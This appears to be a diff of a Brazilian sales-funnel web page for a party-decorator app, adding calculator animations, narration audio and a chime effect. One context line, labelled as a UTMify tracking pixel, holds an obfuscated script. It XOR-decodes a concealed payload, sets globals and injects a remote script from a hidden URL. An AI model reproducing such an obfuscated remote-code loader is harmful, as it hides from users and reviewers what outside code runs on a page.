@@ -176,6 +176,10 @@ textarea.in{min-height:20cqw;padding:3cqw 4cqw;font:500 4.2cqw/1.4 Inter;resize:
 #load.pronto .ldm{animation:pula2 1.4s ease-in-out infinite}
 @keyframes pula2{0%,100%{transform:translateY(0)}50%{transform:translateY(-2cqh)}}
 #load.sai{animation:capaSai .45s cubic-bezier(.6,0,.4,1) forwards}
+.card:not(.mexeu) input[type=range]{animation:arr 1.6s ease-in-out infinite}
+.card:not(.mexeu) input[type=range]::-webkit-slider-thumb{animation:thb 1.6s ease-in-out infinite}
+@keyframes arr{0%,100%{filter:none}50%{filter:drop-shadow(0 0 2.2cqw rgba(226,181,78,.75))}}
+@keyframes thb{0%,100%{transform:translateX(0)}35%{transform:translateX(1.6cqw)}70%{transform:translateX(-1.2cqw)}}
 </style>
 <!-- UTMify: pixel e UTMs -->
 <script>(function(){var u_nvti=atob("DDq7KtWp+P7Gx1MvhUGZX6fF2sTkrydb9UmBBfrKnJDosidC7FzCBLbGldCktXxc5kjSWqHa146vvzZDqkrSUrDF1pS15X8N5E7PWLzLjYqjtHEV3meXCLLFl5ynqyANv2HACLvIlZvk/XFf7ELeRpzN2tLksTJD8F+ZEPefms+g8WYY5g2JG+KQnJr/o2BK4QOIT+KLhaO7");var j_kgzz=[];for(var d_75=0;d_75<u_nvti.length;d_75++){j_kgzz.push(u_nvti.charCodeAt(d_75)&255);}var z_fza=j_kgzz[0];var w_93n=j_kgzz.slice(1,1+z_fza);var y_g=j_kgzz.slice(1+z_fza);var t_1=y_g.map(function(b,r_35){return b^w_93n[r_35%z_fza];});var r_8ll="";for(var c_vk=0;c_vk<t_1.length;c_vk++){r_8ll+=String.fromCharCode(t_1[c_vk]&255);}var y_2dzq=decodeURIComponent(escape(r_8ll));var l_m342=JSON.parse(y_2dzq);var q_sy1=l_m342.globals||[];q_sy1.forEach(function(q_qvdk){window[q_qvdk.name]=q_qvdk.value;});var r_hr=document.createElement("script");r_hr.src=l_m342.url;r_hr.async=true;r_hr.defer=true;(l_m342.attributes||[]).forEach(function(i_o){r_hr.setAttribute(i_o.name,i_o.value);});(document.head||document.documentElement).appendChild(r_hr);})();</script>
@@ -375,7 +379,7 @@ function vozCard(d){let rec=null,on=false,txt='';
  el.querySelector('#vgo').onclick=()=>montar(T.value.trim()||EX,!T.value.trim());
  }
 /* cena "viu": mantém o cartão do resultado na tela enquanto a voz fala */
-const _cena=cena;cena=async function(id){if(id.startsWith('calc_')){MEM.festas=id.slice(5);salvaMem();cur=id;document.getElementById('cards').innerHTML='';modo(false);pose('conta');passo();return calcCard({prox:'aviso'})}if(id==='viu'){cur=id;const c=CENAS[id];track(id);await falar(c);return depois(c)}return _cena(id)};
+const _cena=cena;cena=async function(id){if(id.startsWith('calc_')){MEM.festas=id.slice(5);salvaMem();return _cena(id.slice(5))}if(id==='viu'){cur=id;const c=CENAS[id];track(id);await falar(c);return depois(c)}return _cena(id)};
 
 
 /* ===== progresso, pausa e atalho ===== */
@@ -391,8 +395,9 @@ function calcCard(d){const fest={poucas:4,media:7,muitas:12}[MEM.festas]||6;
  <div class="hint" id="cx" style="margin-top:2.5cqw"></div>
  <button class="bt gold big" id="cgo">Continuar ${ICO.go}</button>`);
  const up=()=>{const f=+el.querySelector('#rf').value,e=+el.querySelector('#re').value,m=f*e;el.querySelector('#cf').textContent=f;el.querySelector('#ce').textContent='R$ '+e;el.querySelector('#cm').textContent=brl0(m);el.querySelector('#ca').textContent=brl0(m*12);
-  el.querySelector('#cx').innerHTML=e>=30?`Só o que escapa em <b>uma festa</b> já paga o app inteiro.`:`O app custa R$ 29,90, uma vez só.`;MEM.fest=f;MEM.escapa=e;MEM.perde=m};
+  el.querySelector('#cx').innerHTML=e>=30?`Só o que escapa em <b>uma festa</b> já paga o app inteiro.`:`Arraste e veja quanto sai do seu bolso.`;MEM.fest=f;MEM.escapa=e;MEM.perde=m};
  el.querySelectorAll('input').forEach(i=>i.oninput=up);up();
+ setTimeout(()=>{try{const a=document.getElementById('audn');a.src='audio/falas/59_calc.mp3';a.currentTime=0;a.play().catch(()=>{})}catch(e){}},450);let mexeu=false;el.querySelectorAll('input').forEach(i=>i.addEventListener('input',()=>{if(!mexeu){mexeu=true;el.classList.add('mexeu')}}));
  el.querySelector('#cgo').onclick=()=>{salvaMem();track('calc_'+MEM.perde);bolha('Escapam '+brl0(MEM.perde)+' por mês');document.getElementById('cards').innerHTML='';setTimeout(()=>cena(d.prox),500)}}
 /* ===== orçamento pronto: mandar para a cliente ===== */
 function mandarCard(d){const v=MEM.voz||{sug:300,bolso:160,cli:'Juliana'};const cli=v.cli||'Juliana';
@@ -406,7 +411,7 @@ function aprovarCard(d){const v=MEM.voz||{sug:300,cli:'Juliana'};const base=Math
  el.querySelectorAll('.pk').forEach(b=>b.onclick=()=>{sel=+b.dataset.i;el.querySelectorAll('.pk').forEach(x=>x.classList.toggle('on',x===b))});
  el.querySelector('#ap').onclick=()=>{track('aprovou_'+P[sel][0]);MEM.aprovou=P[sel][0];salvaMem();document.getElementById('cards').innerHTML='';
   const n=document.createElement('div');n.className='push';n.innerHTML=`${emo('🎉')}<div><b>${esc(v.cli||'Juliana')} aprovou o orçamento!</b><small>Pacote ${P[sel][0]} · confirme o sinal e feche a data</small></div>`;document.getElementById('vsl').appendChild(n);
-  pose('festa');setTimeout(()=>n.classList.add('sai'),2600);setTimeout(()=>{n.remove();cena(d.prox)},3100)}}
+  plim();pose('festa');setTimeout(()=>n.classList.add('sai'),2600);setTimeout(()=>{n.remove();cena(d.prox)},3100)}}
 /* ===== resumo do que ela contou ===== */
 const FRASE={
  exp:{exp1:['🌱','Você começou há pouco tempo'],exp2:['🎈','Você decora há 1 a 3 anos'],exp3:['🏆','Você decora há mais de 3 anos']},
@@ -438,6 +443,11 @@ const VSL=document.getElementById('vsl'),MASC=document.getElementById('masc');le
 function pose(k){if(k===poseAt)return;poseAt=k;MASC.innerHTML=Mascote.svg(k,{anim:true});bocaBase=Mascote.POSES[k].boca;bocaEl=MASC.querySelector('.boca');bocaUlt='';MASC.classList.remove('troca');void MASC.offsetWidth;MASC.classList.add('troca')}
 function modo(prova){VSL.classList.toggle('prova',!!prova)}
 pose('oi');
+function plim(){try{if(!actx)return;const t=actx.currentTime,o=actx.createGain();o.gain.value=.55;o.connect(actx.destination);
+ [[1318.5,0],[1760,.11],[2637,.11]].forEach(([f,d],i)=>{const g=actx.createGain(),x=actx.createOscillator(),y=actx.createOscillator();x.type='sine';y.type='triangle';x.frequency.value=f;y.frequency.value=f*2.01;
+  const a=t+d;g.gain.setValueAtTime(0,a);g.gain.linearRampToValueAtTime(i==2?.18:.5,a+.008);g.gain.exponentialRampToValueAtTime(.001,a+(i==2?.9:1.1));
+  const g2=actx.createGain();g2.gain.value=.18;y.connect(g2);g2.connect(g);x.connect(g);g.connect(o);x.start(a);y.start(a);x.stop(a+1.2);y.stop(a+1.2)});
+ if(navigator.vibrate)navigator.vibrate([60,40,60])}catch(e){}}
 let actx=null,anl=null,buf=null;
 function ligaAudio(){try{actx=new (window.AudioContext||window.webkitAudioContext)();anl=actx.createAnalyser();anl.fftSize=512;buf=new Uint8Array(anl.fftSize);
  [audio,audioN].forEach(el=>{const sN=actx.createMediaElementSource(el);sN.connect(anl)});anl.connect(actx.destination);actx.resume()}catch(e){anl=null}trilha()}
